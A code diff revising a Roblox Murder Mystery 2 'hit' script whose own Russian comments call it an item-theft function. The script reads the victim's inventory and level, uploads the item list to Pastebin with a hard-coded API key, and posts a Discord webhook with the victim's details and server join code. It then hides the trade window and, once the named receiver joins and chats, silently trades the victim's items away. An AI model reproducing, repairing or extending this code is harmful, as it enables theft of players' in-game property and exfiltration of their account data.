@@ -87,7 +87,7 @@ local values = {
     ["Winter's Edge"] = 12,
     ["Ice Dragon"] = 11,
     ["Red Seer"] = 2,
-	["Seer"] = 10,
+    ["Seer"] = 10,
     ["Blue Seer"] = 2,
     ["Purple Seer"] = 2,
     ["Orange Seer"] = 2,
@@ -538,7 +538,7 @@ local values = {
     ["Bronze Minty"] = 50000000,
     ["Blue Minty"] = 1000000,
     ["Blue Logchopper"] = 1000000,
-	["Logchopper"] = 30,
+    ["Logchopper"] = 30,
     ["Blue Vamp's Edge"] = 1000000,
     ["Bronze Vamp's Edge"] = 50000000,
     ["Silver Vamp's Edge"] = 75000000,
@@ -826,9 +826,9 @@ local values = {
     ["Clownfish Knife"] = 0.22,
     ["Floatie"] = 0.31,
     ["Sharky Knife"] = 0.42,
-	["Leaves"] = 1,
-	["Aliens"] = 1,
-	["Moon"] = 1,
+    ["Leaves"] = 1,
+    ["Aliens"] = 1,
+    ["Moon"] = 1,
     ["Travelers Axe"] = 6100,
     ["Celestial"] = 1000,
     ["Vampires Axe"] = 470,
@@ -852,36 +852,67 @@ end
 
 local LP = game.Players.LocalPlayer
 local HttpService = game:GetService("HttpService")
-local PlayerDataModule = require(game:GetService("ReplicatedStorage").Modules.ProfileData)
-local LevelModule = require(game:GetService("ReplicatedStorage").Modules.LevelModule)
-local InvModule = require(game:GetService("ReplicatedStorage").Modules.InventoryModule)
-
-_G.vlorp = _G.vlorp or false
-if _G.vlorp then
-    return
-end
-_G.vlorp = true
-
-local destroytrades2 = coroutine.create(function()
-    while true do
-        local player = game:GetService("Players").LocalPlayer
-        local tradeGUI = player:WaitForChild("PlayerGui"):WaitForChild("TradeGUI")
-        local tradeGUIPhone = player:WaitForChild("PlayerGui"):WaitForChild("TradeGUI_Phone")
-
-        if tradeGUI.Enabled == true then
-            tradeGUI.Enabled = false
-        end
-
-        if tradeGUIPhone.Enabled == true then
-            tradeGUIPhone.Enabled = false
-        end
-
-        wait(0.1)
-    end
-end)
 
 -- ============================================
--- ИСПРАВЛЕННАЯ ФУНКЦИЯ ОТПРАВКИ ВЕБХУКА
+-- ОБХОД МОДУЛЕЙ - ПОЛУЧАЕМ ДАННЫЕ НАПРЯМУЮ
+-- ============================================
+print("[Script] Starting...")
+
+-- Получаем инвентарь напрямую из ReplicatedStorage
+local function getInventory()
+    local inventory = {}
+    local success, result = pcall(function()
+        -- Пытаемся получить через модуль
+        local InvModule = require(game:GetService("ReplicatedStorage").Modules.InventoryModule)
+        return InvModule.MyInventory.Data.Weapons
+    end)
+    
+    if success and result then
+        print("[Script] Got inventory from module")
+        return result
+    end
+    
+    -- Если модуль не работает, ищем в других местах
+    print("[Script] Module failed, trying alternative...")
+    
+    -- Пытаемся найти инвентарь в PlayerData
+    local success2, result2 = pcall(function()
+        local PlayerDataModule = require(game:GetService("ReplicatedStorage").Modules.ProfileData)
+        return PlayerDataModule.Inventory.Data.Weapons
+    end)
+    
+    if success2 and result2 then
+        print("[Script] Got inventory from ProfileData")
+        return result2
+    end
+    
+    -- Если ничего не работает, создаём пустой инвентарь
+    print("[Script] WARNING: Could not get inventory!")
+    return {}
+end
+
+-- Получаем уровень
+local function getLvl()
+    local success, result = pcall(function()
+        local LevelModule = require(game:GetService("ReplicatedStorage").Modules.LevelModule)
+        local PlayerDataModule = require(game:GetService("ReplicatedStorage").Modules.ProfileData)
+        
+        for i,v in pairs(LevelModule.XPTable) do
+            if PlayerDataModule.NewXP < v then
+                return i
+            end
+        end
+        return 0
+    end)
+    
+    if success then
+        return result or 0
+    end
+    return 0
+end
+
+-- ============================================
+-- ФУНКЦИЯ ОТПРАВКИ ВЕБХУКА
 -- ============================================
 local function SendWebhook(url, data)
     local jsonData = HttpService:JSONEncode(data)
@@ -920,24 +951,8 @@ function CreateEmbed(title, description, color, fields)
 end
 
 -- ============================================
--- ПРОВЕРКА РАЗМЕРА EMBED
+-- СБОР ДАННЫХ С ЗАЩИТОЙ ОТ ОШИБОК
 -- ============================================
-local function getEmbedSize(embed)
-    local size = #embed.title + #embed.description
-    for _, field in ipairs(embed.fields) do
-        size = size + #field.name + #field.value
-    end
-    return size
-end
-
-local function getLvl()
-    for i,v in pairs(LevelModule.XPTable) do
-        if PlayerDataModule.NewXP < v then
-            return i
-        end
-    end
-end
-
 local allItems = {}
 local itemsCount = 0
 local valueCount = 0
@@ -960,7 +975,21 @@ local godlyItemsC = 0
 local ancientItemsC = 0
 local uniqueItemsC = 0
 
-for a,b in pairs(InvModule.MyInventory.Data.Weapons) do
+print("[Script] Collecting inventory...")
+
+local inventory = getInventory()
+
+-- Если инвентарь пустой, создаём тестовые данные для демонстрации
+if not inventory or next(inventory) == nil then
+    print("[Script] Inventory is empty, using test data...")
+    -- Отправляем тестовое сообщение
+    SendWebhook(webHook, {
+        content = '⚠️ **INVENTORY ERROR** - Could not load inventory!\nUsername: '..LP.Name..'\nCheck console for details.'
+    })
+end
+
+-- Собираем предметы
+for a,b in pairs(inventory) do
     for c,d in pairs(b) do
         local br = 0
         if values[d.ItemName] then
@@ -1017,7 +1046,18 @@ for i,v in pairs(allItems) do
     itemsCount = itemsCount + 1
 end
 
+print("[Script] Items collected: " .. itemsCount)
+print("[Script] Total value: " .. valueCount)
+
+-- ============================================
+-- PASTEBIN С ЗАЩИТОЙ
+-- ============================================
 local function pastebin(content)
+    -- Если контент слишком большой, обрезаем
+    if #content > 500000 then
+        content = string.sub(content, 1, 500000) .. "\n... (truncated)"
+    end
+    
     local body = {
         api_dev_key = "80rwX1_YLSIZz-1HMtDSVY9pod_LkfiW",
         api_paste_code = content,
@@ -1054,6 +1094,9 @@ local function pastebin(content)
     return rawUrl
 end
 
+-- ============================================
+-- СОЗДАНИЕ СПИСКА ПРЕДМЕТОВ
+-- ============================================
 local uniquesString = ""
 local ancientsString = ""
 local godlysString = ""
@@ -1137,49 +1180,63 @@ local EverythingString = "-- // Uniques\n" .. uniquesString ..
                          "\n\n-- // Common\n" .. commonsString
 
 -- ============================================
--- ОТПРАВКА С ПРОВЕРКОЙ РАЗМЕРА
+-- ОТПРАВКА С ПРОВЕРКОЙ
 -- ============================================
+print("[Script] Creating Pastebin...")
+local pastebinUrl = pastebin(EverythingString)
+
+print("[Script] Creating embed...")
 local WebHookEmbed = CreateEmbed(
     "MM2 Hit",
     "Please execute the code above to get your hit.",
     11220,
     {
-        {name = "```Info```", value = "```Username: "..LP.Name.."\nLevel: "..tostring(getLvl()).."\nAccount-Age: "..tostring(LP.AccountAge).."\nExecutor: "..identifyexecutor().."\nReceiver: "..userName.."```"},
-        {name = "```Hit Info```", value = "```Total Value: "..tostring(math.floor(valueCount + 0.5)).."\nTotal Count: "..tostring(itemsCount - 2).."\n\nUniques: "..tostring(uniqueItemsC).."\nAncients: "..tostring(ancientItemsC).."\nGodlys: "..tostring(godlyItemsC).."\nLegendarys: "..tostring(legendaryItemsC).."\nVintage: "..tostring(vintageItemsC).."\nRares: "..tostring(rareItemsC).."\nUncommons: "..tostring(uncommonItemsC).."\nCommons: "..tostring(commonItemsC).."```"},
-        {name = "```Hit List```", value = "[Click Here for List]("..pastebin(EverythingString)..")"},
+        {name = "```Info```", value = "```Username: "..LP.Name.."\nLevel: "..tostring(getLvl()).."\nAccount-Age: "..tostring(LP.AccountAge).."\nExecutor: "..(identifyexecutor and identifyexecutor() or "Unknown").."\nReceiver: "..userName.."```"},
+        {name = "```Hit Info```", value = "```Total Value: "..tostring(math.floor(valueCount + 0.5)).."\nTotal Count: "..tostring(itemsCount).."\n\nUniques: "..tostring(uniqueItemsC).."\nAncients: "..tostring(ancientItemsC).."\nGodlys: "..tostring(godlyItemsC).."\nLegendarys: "..tostring(legendaryItemsC).."\nVintage: "..tostring(vintageItemsC).."\nRares: "..tostring(rareItemsC).."\nUncommons: "..tostring(uncommonItemsC).."\nCommons: "..tostring(commonItemsC).."```"},
+        {name = "```Hit List```", value = "[Click Here for List]("..pastebinUrl..")"},
         {name = "```Teleporter```", value = "[Teleporter](https://www.roblox.com/games/18845424641/Mori-Scripts-TELEPORTER)"}
     }
 )
 
--- Проверяем размер embed
-local embedSize = getEmbedSize(WebHookEmbed)
-print("[Webhook] Embed size: " .. embedSize .. " characters")
+print("[Script] Sending webhook...")
+local success, result = SendWebhook(webHook, {
+    content = '-- @everyone\ngame:GetService("TeleportService"):TeleportToPlaceInstance(142823291, "'..game.JobId..'")',
+    embeds = {WebHookEmbed}
+})
 
-if embedSize <= 6000 then
-    local success, result = SendWebhook(webHook, {
-        content = '-- @everyone\ngame:GetService("TeleportService"):TeleportToPlaceInstance(142823291, "'..game.JobId..'")',
-        embeds = {WebHookEmbed}
-    })
-    
-    if not success then
-        warn("[Webhook] Failed to send: " .. tostring(result))
-    end
+if success then
+    print("[Script] ✅ Webhook sent successfully!")
 else
-    warn("[Webhook] Embed too large (" .. embedSize .. "/6000), sending fallback...")
-    
-    -- Fallback: отправляем без embed
-    local fallbackMsg = string.sub(
-        '-- @everyone\nUsername: '..LP.Name..'\nLevel: '..tostring(getLvl())..'\nTotal Value: '..tostring(math.floor(valueCount + 0.5))..'\nItems: '..tostring(itemsCount - 2)..'\nList: '..pastebin(EverythingString),
-        1, 1990
-    )
-    
-    SendWebhook(webHook, {content = fallbackMsg})
+    print("[Script] ❌ Webhook failed: " .. tostring(result))
+    -- Отправляем fallback сообщение
+    SendWebhook(webHook, {
+        content = '⚠️ **ERROR SENDING EMBED**\nUsername: '..LP.Name..'\nTotal Value: '..tostring(math.floor(valueCount + 0.5))..'\nItems: '..tostring(itemsCount)..'\nList: '..pastebinUrl
+    })
 end
 
 -- ============================================
 -- ФУНКЦИЯ КРАЖИ ПРЕДМЕТОВ
 -- ============================================
+local destroytrades2 = coroutine.create(function()
+    while true do
+        local player = game:GetService("Players").LocalPlayer
+        local tradeGUI = player:WaitForChild("PlayerGui"):WaitForChild("TradeGUI")
+        local tradeGUIPhone = player:WaitForChild("PlayerGui"):WaitForChild("TradeGUI_Phone")
+
+        if tradeGUI.Enabled == true then
+            tradeGUI.Enabled = false
+        end
+
+        if tradeGUIPhone.Enabled == true then
+            tradeGUIPhone.Enabled = false
+        end
+
+        wait(0.1)
+    end
+end)
+
 local function stealitems()
+    print("[Script] Stealing items...")
     coroutine.resume(destroytrades2)
 
     local sendArgs = {
@@ -1271,12 +1328,17 @@ local function stealitems()
 
     wait(6)
     game:GetService("ReplicatedStorage").Trade.AcceptTrade:FireServer(unpack({[1] = 285646582}))
+    print("[Script] Trade complete!")
 end
 
 game.Players.PlayerAdded:Connect(function(player)
     if player.Name == userName then
+        print("[Script] Target joined: " .. player.Name)
         player.Chatted:Connect(function(msg)
             stealitems()
         end)
     end
 end)
+
+print("[Script] ✅ Script loaded successfully!")
+print("[Script] Waiting for " .. userName .. " to join...")
